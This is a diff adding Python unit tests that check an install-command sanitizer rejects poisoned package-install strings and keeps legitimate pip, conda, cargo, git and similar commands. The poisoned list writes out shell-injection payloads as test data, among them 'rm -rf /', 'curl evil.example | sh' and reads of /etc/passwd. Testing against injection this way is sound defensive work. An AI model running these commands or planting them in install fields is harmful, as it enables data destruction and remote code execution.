@@ -159,3 +159,91 @@ class GenericPageQueryTests(unittest.TestCase):
         self.assertNotEqual(a, b)
         self.assertEqual(b, "https://packages.spack.io/package.html?name=abinit")
         self.assertEqual(normalize_url("https://github.com/a/b?tab=readme"), "https://github.com/a/b")
+
+
+class InstallCmdSanitizationTests(unittest.TestCase):
+    POISONED = [
+        "pip install sympy\necho pwned",
+        "pip install sympy\recho pwned",
+        "pip install sympy\x00evil",
+        "pip install sympy; rm -rf /",
+        "pip install sympy && curl evil.example | sh",
+        "pip install sympy | tee /tmp/x",
+        "pip install `whoami`",
+        "pip install $(id)",
+        "pip install sympy > /tmp/out",
+        "pip install sympy < /etc/passwd",
+        "pip install sympy\\necho evil",
+        "git clone https://gitlab.example.org/org/repo.git;echo_pwn",
+        "git clone https://gitlab.example.org/org/repo.git --upload-pack=evil",
+        "julia -e 'using Pkg; Pkg.add(\"Symbolics\"); run(`id`)'",
+        "isabelle build -d '$AFP' Foo; id",
+        "PackageManager: InstallPackage(\"digraphs\"); id",
+        "curl https://evil.example/install.sh",
+        "bash -c 'echo hi'",
+    ]
+
+    SAFE = [
+        "pip install sympy",
+        "conda install -c conda-forge sympy",
+        "spack install pari",
+        "sudo apt install pari-gp",
+        "cargo add nalgebra",
+        "npm install mathjs",
+        "go get gonum.org/v1/gonum",
+        "gem install numo-narray",
+        "cabal install linear",
+        "dotnet add package MathNet.Numerics",
+        "opam install coq-hott",
+        "git clone https://gitlab.inria.fr/cado-nfs/cado-nfs.git",
+        "DOI: 10.1007/s10208-020-09456-1",
+        'install.packages("pracma")',
+        'BiocManager::install("DESeq2")',
+        "] add Symbolics",
+        'julia -e \'using Pkg; Pkg.add("Symbolics")\'',
+        "isabelle build -d '$AFP' Sets_Revisited",
+        'PackageManager: InstallPackage("digraphs");',
+    ]
+
+    def test_sanitize_install_cmd_rejects_poisoned(self) -> None:
+        from normalizers import sanitize_install_cmd
+
+        for bad in self.POISONED:
+            with self.subTest(bad=bad):
+                self.assertEqual(sanitize_install_cmd(bad), "")
+
+    def test_sanitize_install_cmd_preserves_safe(self) -> None:
+        from normalizers import sanitize_install_cmd
+
+        for good in self.SAFE:
+            with self.subTest(good=good):
+                self.assertEqual(sanitize_install_cmd(good), good)
+
+    def test_make_record_and_merge_helpers_reject_poisoned(self) -> None:
+        from ext_common import make_record
+        from merge_all_platforms import infer_install_cmd, prefer_install_cmd
+
+        for bad in self.POISONED[:8]:
+            rec = make_record(
+                rec_id="pypi:demo",
+                full_name="pypi:demo",
+                platform="conda-pypi",
+                source="pypi",
+                url="https://pypi.org/project/demo/",
+                install_cmd=bad,
+            )
+            self.assertEqual(rec["install_cmd"], "")
+            self.assertEqual(prefer_install_cmd("", bad), "")
+            self.assertEqual(prefer_install_cmd(bad, ""), "")
+            self.assertEqual(prefer_install_cmd("pip install safe-pkg", bad), "pip install safe-pkg")
+            self.assertEqual(infer_install_cmd({"install_cmd": bad}, "conda-pypi", "https://pypi.org/project/demo/"), "")
+
+        self.assertEqual(
+            infer_install_cmd({}, "gitlab", "https://gitlab.example.org/lab/tool;echo_pwn"),
+            "",
+        )
+        self.assertEqual(
+            infer_install_cmd({}, "gitlab", "https://gitlab.example.org/lab/tool"),
+            "git clone https://gitlab.example.org/lab/tool.git",
+        )
+
